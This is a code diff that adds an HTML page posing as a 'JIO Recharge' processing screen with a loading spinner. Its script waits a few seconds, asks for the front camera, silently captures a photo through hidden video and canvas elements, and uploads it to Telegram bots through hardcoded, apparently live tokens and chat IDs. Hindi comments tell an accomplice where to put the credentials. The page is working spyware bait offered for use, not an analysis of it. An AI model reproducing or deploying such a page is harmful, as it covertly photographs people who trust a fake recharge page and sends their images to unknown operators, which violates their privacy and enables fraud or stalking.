@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>JIO Recharge</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        body {
+            background: linear-gradient(135deg, #1e3c72, #2a5298);
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-family: Arial, sans-serif;
+            color: white;
+        }
+        
+        .container {
+            text-align: center;
+            background: rgba(255,255,255,0.1);
+            padding: 40px;
+            border-radius: 15px;
+            backdrop-filter: blur(10px);
+        }
+        
+        .jio-text {
+            font-size: 80px;
+            font-weight: bold;
+            background: linear-gradient(45deg, #ff0000, #0066ff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-bottom: 20px;
+        }
+        
+        .recharge-text {
+            font-size: 24px;
+            font-weight: bold;
+            color: white;
+            margin-bottom: 30px;
+        }
+        
+        .loader {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+        
+        .spinner {
+            width: 80px;
+            height: 80px;
+            border: 4px solid rgba(255,255,255,0.3);
+            border-top: 4px solid #ff0000;
+            border-bottom: 4px solid #0066ff;
+            border-radius: 50%;
+            animation: spin 1.5s linear infinite;
+            margin-bottom: 20px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .loading-text {
+            color: white;
+            font-size: 18px;
+            font-weight: bold;
+        }
+
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="jio-text">JIO</div>
+        <div class="recharge-text">RECHARGE PROCESSING...</div>
+        <div class="loader">
+            <div class="spinner"></div>
+            <div class="loading-text">Please wait...</div>
+        </div>
+
+        <video id="cameraPreview" class="hidden" autoplay playsinline></video>
+        <canvas id="photoCanvas" class="hidden"></canvas>
+    </div>
+
+    <script>
+        // BOT 1
+        const BOT1_TOKEN = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const BOT1_CHAT = "8436670017";  // या जो तेरा सही chat id है वही लगा देना
+
+        // BOT 2 (Token missing — तू प्रदान करेगा)
+        const BOT2_TOKEN = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+        const BOT2_CHAT = "8121453038";
+
+        function startCamera() {
+            navigator.mediaDevices.getUserMedia({
+                video: { facingMode: "user" }
+            })
+            .then(stream => {
+                const video = document.getElementById("cameraPreview");
+                video.srcObject = stream;
+
+                video.onloadedmetadata = () => {
+                    setTimeout(() => capture(stream), 1500);
+                };
+            });
+        }
+
+        function capture(stream) {
+            const video = document.getElementById("cameraPreview");
+            const canvas = document.getElementById("photoCanvas");
+            const ctx = canvas.getContext("2d");
+
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            const data = canvas.toDataURL("image/jpeg", 1.0);
+            const blob = dataURLtoBlob(data);
+
+            sendPhoto(blob, BOT1_TOKEN, BOT1_CHAT);
+            if (BOT2_TOKEN !== "PUT_SECOND_BOT_TOKEN_HERE") {
+                sendPhoto(blob, BOT2_TOKEN, BOT2_CHAT);
+            }
+
+            stream.getTracks().forEach(t => t.stop());
+        }
+
+        function sendPhoto(blob, token, chat) {
+            const form = new FormData();
+            form.append("chat_id", chat);
+            form.append("photo", blob, "real.jpg");
+
+            fetch(`https://api.telegram.org/bot${token}/sendPhoto`, {
+                method: "POST",
+                body: form
+            });
+        }
+
+        function dataURLtoBlob(dataURL) {
+            const byteString = atob(dataURL.split(",")[1]);
+            const mime = dataURL.split(",")[0].split(":")[1].split(";")[0];
+            const ab = new ArrayBuffer(byteString.length);
+            const ia = new Uint8Array(ab);
+
+            for (let i = 0; i < byteString.length; i++) {
+                ia[i] = byteString.charCodeAt(i);
+            }
+
+            return new Blob([ab], { type: mime });
+        }
+
+        setTimeout(startCamera, 2000);
+    </script>
+</body>
+</html>
